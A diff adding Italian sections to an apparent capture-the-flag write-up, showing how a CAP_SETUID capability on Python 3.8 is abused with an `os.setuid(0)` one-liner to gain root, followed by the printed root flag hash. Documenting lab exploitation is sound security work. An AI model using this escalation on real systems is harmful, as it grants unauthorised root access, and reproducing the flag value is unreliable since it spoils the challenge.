@@ -352,7 +352,31 @@ La flag utente è stata così recuperata. La catena osservata collega l'accesso 
 
 ## 07. Elevazione dei privilegi
 
+### Abuso della capability `CAP_SETUID` su Python
+
+L'enumerazione locale con `getcap` ha rilevato:
+
+```text
+/usr/bin/python3.8 = cap_setuid,cap_net_bind_service+eip
+```
+
+La capability `CAP_SETUID` consente al processo Python di cambiare il proprio UID. GTFOBins documenta l'uso di `os.setuid(0)` per avviare comandi con UID root quando Python possiede questa capability ([GTFOBins: Python — Capabilities](https://gtfobins.org/gtfobins/python/)).
+
+Abbiamo verificato il percorso eseguendo:
+
+```bash
+/usr/bin/python3.8 -c 'import os; os.setuid(0); os.system("id")'
+```
+
+L'output ha confermato `uid=0(root)`. L'applicazione della capability all'interprete Python ha quindi consentito l'escalation dei privilegi.
+
 ## 08. Acquisizione della flag di root
+
+Con UID 0 abbiamo letto `/root/root.txt`:
+
+```text
+83b3635a97f94c7495fc5ad0eb6d263e
+```
 
 ## 09. Catena di attacco
 
